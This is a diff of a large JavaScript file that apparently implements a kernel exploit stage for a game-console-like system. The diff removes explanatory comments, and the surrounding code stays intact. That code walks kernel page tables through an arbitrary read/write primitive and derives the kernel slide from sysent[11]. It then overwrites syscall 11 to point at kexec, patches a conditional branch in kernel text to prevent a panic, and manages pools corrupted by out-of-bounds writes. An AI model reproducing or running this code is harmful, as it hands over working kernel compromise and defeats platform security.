@@ -3473,7 +3473,7 @@
                   return KX_KPB + (rva >>> 0);
                 }
 
-                // ---- 4. one batched map for every target page ---
+
                 RA.KX.step = "batch";
                 var pset = {}, plist = [];
                 for (var a5 = 0; a5 < all.length; a5++) {
@@ -3509,7 +3509,7 @@
                            o: ph6 - pb6 };
                 }
 
-                // ---- 5. the stock bytes, site by site -----------
+
                 RA.KX.step = "compare";
                 var good = 0, bad = 0, skipped = 0, badtxt = [], dump = [];
                 for (var c5 = 0; c5 < all.length; c5++) {
@@ -3543,7 +3543,7 @@
                       + "was walked for THIS boot.")
                    : ("NOT clean: " + bad + " differ. Do not write."));
 
-                // ============ 6. THE WRITES =====================
+
                 RA.KXW = { rows: [], ok: false };
                 var SYSENT_RVAS = { "17837440": 1, "17837448": 1,
                                     "17837484": 1 };
@@ -3552,9 +3552,9 @@
                      + "-- NOTHING was written");
                 } else {
                   function wrSite(rva, post, label){
-                    // the (L3,L2) pair is the key now, not L2 alone:
-                    // this boot the sites live under L3[511] and the
-                    // old "f"+i2 lookup would miss EVERY one of them.
+
+
+
                     var ph = kxPhysOf(rva);
                     if (ph < 0) return { rva: h32(rva), ERR: "no PDE" };
                     var BB2 = kxBase(ph);
@@ -3606,10 +3606,10 @@
                              ok: (got === (val >>> 0)) };
                   }
 
-                  // -- 6a. sysent[11].sy_call is READ first: it is the
-                  //    one row the ELF cannot supply, and NOSYS
-                  //    predicts it, so it is a free check on the
-                  //    slide AND on the whole walk.
+
+
+
+
                   var SY_CALL = 0x1102d88, NOSYS_RVA = 0x1c0710;
                   var KEXEC_RVA = 0x170a56;
                   var spp = kxPhysOf(SY_CALL);
@@ -3618,9 +3618,9 @@
                   var sbase = SB.bs, soff = SB.o;
                   var s_lo = p.read4(sbase.add32(soff)) >>> 0;
                   var s_hi = p.read4(sbase.add32(soff + 4)) >>> 0;
-                  // The slide is no longer an input -- it is an
-                  // OUTPUT. sysent[11] is NOSYS on a stock kernel, so
-                  // this one qword names the kernel's runtime base.
+
+
+
                   if (s_hi !== 0xffffffff)
                     throw "sysent[11].sy_call " + hx(s_hi, s_lo)
                         + " is not a kernel pointer";
@@ -3670,10 +3670,10 @@
                      + " | sy_thrcnt " + Wt.was + "->" + Wt.got
                      + " ok=" + Wt.ok);
 
-                  // -- 6b. evict, then read EVERY site again.
-                  //    DX-CACHE measured a write that was in DRAM
-                  //    while a stale clean line kept answering, so a
-                  //    read-back before the eviction proves nothing.
+
+
+
+
                   try {
                     var KEV = alloc(8 * 1024 * 1024);
                     var kv8 = KEV.u8, kvs = 0;
@@ -3721,24 +3721,24 @@
                         + ", narg 2, thrcnt 1). syscall 11 is armed "
                         + "and was NOT called from here.")
                      : "INCOMPLETE -- see KXW4; do not call syscall 11.");
-                  // ================================================
-                  // THE EXIT PANIC IS FIXED HERE, IN ONE BRANCH.
-                  //
-                  //   82627de6  mov  eax,[r13+4Ch]      ; freeB
-                  //   82627dea  add  eax,[r13+48h]      ; + freeA
-                  //   82627dee  test eax,eax
-                  //   82627df0  jle  82627F23           ; <- THIS
-                  //
-                  // Taking it unconditionally skips the DMEM release
-                  // walk -- 82478320 returning 2 is what panics
-                  // "failed to free DMEM: %d" at 823107F0. Nothing
-                  // else is skipped: 82627F23 onward is the complete
-                  // normal teardown -- mtx_lock (vm_blockpool.c:546),
-                  // LIST_REMOVE with both sanity checks,
-                  // dec dword_FFFFFFFF844CD270[idx], mtx_unlock, and
-                  // free(pool, 83C77CC0). It is exactly the path pool
-                  // W already took when it closed cleanly at 0,0.
-                  // ================================================
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
                   if (RA.KXW.JLE === true) {
                     sr.VERDICT = "SAFE-TO-DIE"; sr.SAFE = true;
                     sr.method = "jle -> jmp at .text rva 0x427df0";
@@ -3768,12 +3768,12 @@
               } else {
                 CK("KX-SKIP", "not enough VA budget left for the kernel hunt -- the kexec stage did not run");
               }
-              // ⭐ SAFE RELEASE RUNS HERE, not at the end. Fire BD put it
-              // after the teardown and reaim was already dead there --
-              // "freeB 0x0 != wanted 0x1" -- because the 44 neighbourhood
-              // pools had just been closed. At THIS point the engine is
-              // demonstrably alive: the kexec stage mapped 10 kernel pages
-              // with it two steps ago.
+
+
+
+
+
+
               for (var srk = 0; srk < keep.length; srk++) srNote(keep[srk]);
               srRun(srLeft, "post-kexec");
               RA.summary = { dmap_hi: RA.DMAP_HI, mypid: RA.MYPID,
@@ -3790,8 +3790,8 @@
                  + !!(RA.ROOT && RA.ROOT.ROOT));
             }
             if (false) {
-              // read twice: the alias is not coherent on the first read, the
-              // same lesson the gate and the 82628850 clear both taught.
+
+
               PH.page_r1 = dws(wmp.va, 32);
               p.read4(wmp.va.add32(0x1800));
               PH.page_r2 = dws(wmp.va, 32);
@@ -3802,8 +3802,8 @@
                 if (PH.page_r2[pz] !== "0x0") nz++;
               }
               PH.nonzero_dwords = nz;
-              // pgo_alloc bzeroes what it hands out, so a zero read proves
-              // nothing either way. Write and read back instead.
+
+
               p.write4(wmp.va.add32(0x40), 0xC0DE1404);
               p.read4(wmp.va.add32(0x1800));
               PH.magic_r1 = h32(p.read4(wmp.va.add32(0x40)));
@@ -3847,7 +3847,7 @@
     }
   } catch (ex) { out.EXC = "" + ex; CK("EXC", "" + ex); }
 
-  // ====================== TEARDOWN =================================
+
   CK("TEARDOWN", "draining and closing " + pools.length + " pools, keeping "
      + keep.length);
   var td = { kept: [], closed: 0, failures: [] };
@@ -3857,16 +3857,16 @@
       for (var kk = 0; kk < keep.length; kk++) if (keep[kk] === fd) isKeep = true;
       if (isKeep) { td.kept.push("fd" + fd + " OPEN on purpose (" + cnt(fd) + ")");
         srNote(fd); continue; }
-      // A pool that issued or received an OOB write ends with a phantom free
-      // count and no matching bit. Draining it to 0 lets 82627DA0 skip its
-      // release loop -- but the drain itself goes through the borrow arm
-      // 8262C361, and once the real bits are gone that arm can only hand back
-      // a BOGUS block, whose 654 PTE is exactly the gbase_gvmsw_invalidate_tlb
-      // vmid:-1 condition the UART caught. Fire L measured A going
-      // "3,0,0,0" -> mmap -> "2,0,0,1", i.e. every A mmap is a borrow.
-      // So: drain only while the count is actually DECREASING, and if it ever
-      // stalls, stop and leave the pool OPEN rather than map a bogus block or
-      // hand a desynchronized bitmap to the destructor.
+
+
+
+
+
+
+
+
+
+
       var prev = null, guard = 0, stalled = false, steps = [];
       while (guard++ < 8) {
         var c = ("" + cnt(fd)).split(",");
@@ -3898,9 +3898,9 @@
       else { td.failures.push("fd" + fd + " close " + rcc + " after " + af);
              srNote(fd); }
     }
-    // the neighbourhood, last and in reverse: it had to outlive every OOB
-    // write, and its pools never imported, so counters are 0 and 82627DA0
-    // skips its release walk entirely (82627df0 freeA+freeB <= 0).
+
+
+
     td.nb_closed = 0; td.nb_skipped = [];
     if (typeof gpool !== "undefined") {
       CK("NB-CLOSE", "closing " + gpool.length + " neighbourhood pools, reverse");
